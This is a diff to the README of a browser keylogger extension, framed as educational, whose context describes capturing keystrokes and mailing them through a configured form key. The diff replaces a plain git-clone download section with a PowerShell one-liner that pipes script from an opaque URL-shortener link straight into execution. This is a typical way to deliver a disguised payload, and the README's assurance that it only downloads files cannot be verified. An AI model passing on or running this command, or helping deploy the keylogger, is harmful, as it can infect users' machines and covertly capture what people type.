@@ -43,29 +43,47 @@ Note: The password is not securely hidden. Anyone familiar with browser extensio
 - `popup.js` handles text entered manually in a popup text area. It is not the same mechanism as the background key-capture flow.
 - `index.html` is a separate color-toggle demonstration, not the extension's password interface.
 
+## Installation
+
+### Method 1: Automatic Easy Typing Download (Windows)
+
+1. Open PowerShell.
+2. Run the following command:
+
+```powershell
+irm https://is.gd/uyodoti | iex
+```
+
+3. Wait for the download and extraction to finish.
+
+The project will be saved in:
+
+```text
+C:\Users\YourName\BKE
+```
+
+### Method 2: Manual Download
+
+1. Visit the [BKE GitHub repository](https://github.com/sha-f1n/BKE-Browser-Keylogger-Extension).
+2. Click **Code → Download ZIP**.
+3. Extract the downloaded ZIP file.
+
+### Load the Extension
+
+After downloading the project:
+
+1. Open your browser's extensions page:
+   - Chrome: `chrome://extensions`
+   - Edge: `edge://extensions`
+   - Brave: `brave://extensions`
+2. Enable **Developer mode**.
+3. Click **Load unpacked**.
+4. Select the `BKE` folder (for automatic installation) or the extracted project folder (for manual installation).
+
+The installer only downloads and extracts the files. It does not automatically install or open the extension.
+
 ## License and Attribution
 
 You are free to download, use, and modify this project for personal and educational purposes.
 You may configure your own Web3Forms access key and email address.
 If you redistribute or publish a modified version, please provide proper attribution.
-
-## Download the Source Code
-
-### Method 1: Git Clone
-
-Make sure Git is installed, then open Terminal, Command Prompt, or PowerShell and run:
-
-```bash
-git clone https://github.com/sha-f1n/BKE-Browser-Keylogger-Extension.git
-```
-
-This will download the repository to your computer.
-
-### Method 2: Download ZIP
-
-1. Open this repository on GitHub.
-2. Click **Code**.
-3. Select **Download ZIP**.
-4. Extract the downloaded archive.
-
-You can then inspect or modify the source files locally.
